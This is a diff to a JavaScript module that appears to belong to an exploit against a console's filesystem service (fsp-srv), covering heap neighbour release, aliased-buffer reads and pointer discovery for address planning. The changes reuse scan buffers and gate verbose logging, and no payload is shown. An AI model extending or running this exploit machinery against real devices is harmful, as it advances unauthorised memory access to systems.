@@ -1,5 +1,5 @@
 import coreRuntime, {waitMs} from "../runtime.mjs";
-import {verboseLog} from "../logger.mjs";
+import {isVerboseLogging, verboseLog} from "../logger.mjs";
 
 const {
     CachePlan,
@@ -94,10 +94,18 @@ export async function captureReleaseBaseline({
     config,
     candidateHandle,
     primeHex,
-    helpers
+    helpers,
+    reuse = null
 }) {
-    const previousBuffer = allocPage(config.CACHE_READ_SIZE + 0x2000);
-    const currentBuffer = allocPage(config.CACHE_READ_SIZE + 0x2000);
+    /*
+     * A blind-sweep retry passes the first sweep's two buffers back in: both pages stay live
+     * after a sweep, and the memset below erases whatever the sweep left in them, so a
+     * re-capture costs no second 2 MiB pair.
+     */
+    const previousBuffer = reuse?.previousBuffer ||
+        allocPage(config.CACHE_READ_SIZE + 0x2000);
+    const currentBuffer = reuse?.currentBuffer ||
+        allocPage(config.CACHE_READ_SIZE + 0x2000);
 
     /*
      * Compare the live buffers in place. Copying two MiB per release round would
@@ -184,10 +192,12 @@ export async function releaseNeighborsAndFindPointers({
          * NCA bytes carries almost none. Comparing this score across runs is how the block
          * placement stops being invisible.
          */
-        await verboseLog("WINDOW SCORE: sampled=0x" + scoreEnd.toString(16) +
-            " of 0x" + baseline.prevEnd.toString(16) + " · words=" + score.words +
-            " · caps=" + score.caps + " · tables=" + score.tables +
-            " · ptrs=" + score.ptrs + " · blockPtrs=" + score.blockPtrs);
+        if (isVerboseLogging()) {
+            await verboseLog("WINDOW SCORE: sampled=0x" + scoreEnd.toString(16) +
+                " of 0x" + baseline.prevEnd.toString(16) + " · words=" + score.words +
+                " · caps=" + score.caps + " · tables=" + score.tables +
+                " · ptrs=" + score.ptrs + " · blockPtrs=" + score.blockPtrs);
+        }
     }
 
     let readError = null;
@@ -236,15 +246,15 @@ export async function releaseNeighborsAndFindPointers({
             releaseRounds++;
 
             /*
-             * Observation only: which neighbour release moved bytes in the aliased read,
-             * and by how much. The yield is what decides whether the discovery finds a
-             * pointer at all (0, 1, 6 and 15 changed links across the first runs), and
-             * nothing logged it per round. No decision reads this line.
+             * Observation only: which neighbour release moved bytes in the aliased read, and by
+             * how much. No decision reads this line.
              */
-            await verboseLog("DISCOVERY ROUND: release=" + releaseIndex + "/" +
-                neighbors.length + " neighbor=" + neighbor.name +
-                " delivered=0x" + scan.curEnd.toString(16) +
-                " changed=" + scan.clCount + " candidates=" + scan.candidates.length);
+            if (isVerboseLogging()) {
+                await verboseLog("DISCOVERY ROUND: release=" + releaseIndex + "/" +
+                    neighbors.length + " neighbor=" + neighbor.name +
+                    " delivered=0x" + scan.curEnd.toString(16) +
+                    " changed=" + scan.clCount + " candidates=" + scan.candidates.length);
+            }
 
             const tmp = bufPrev;
             bufPrev = bufCur;
@@ -287,9 +297,11 @@ export async function releaseNeighborsAndFindPointers({
             totalChangedLinks += mscan.clCount;
             monitoringRounds++;
 
-            await verboseLog("DISCOVERY ROUND: monitor=" + monitorIndex +
-                " delivered=0x" + mscan.curEnd.toString(16) +
-                " changed=" + mscan.clCount + " candidates=" + mscan.candidates.length);
+            if (isVerboseLogging()) {
+                await verboseLog("DISCOVERY ROUND: monitor=" + monitorIndex +
+                    " delivered=0x" + mscan.curEnd.toString(16) +
+                    " changed=" + mscan.clCount + " candidates=" + mscan.candidates.length);
+            }
 
             const mtmp = bufPrev;
             bufPrev = bufCur;
@@ -645,6 +657,9 @@ export async function qualifyAddressPlan({
                                         addTimingValue(timingProfile, "rootLookup", rootTiming.lookupMs);
                                         addTimingValue(timingProfile, "rootChunksRead", rootTiming.chunksRead);
                                         addTimingValue(timingProfile, "rootWordReads", rootTiming.wordReads);
+                                        addTimingValue(timingProfile, "rootTailMs", rootTiming.tailMs || 0);
+                                        addTimingValue(timingProfile, "rootViewMs", rootTiming.viewMs || 0);
+                                        timingProfile.rootCapturePath = rootTiming.capturePath;
                                     }
                                 } catch (rootError) {
                                     addressFailureReason = "root-inspection-failed";
@@ -832,10 +847,6 @@ function decideSeedVerdict({
     return "stop";
 }
 
-/**
- * Rank the cache-block heads that changed, using pointer shape and stable-tail
- * evidence. The pointer scan stops at the shorter valid span of the two snapshots.
- */
 /**
  * Count structure-like values in the captured window, to tell a window that landed in
  * fsp-srv's caches from one that landed in a barren region. The geometry comes from the
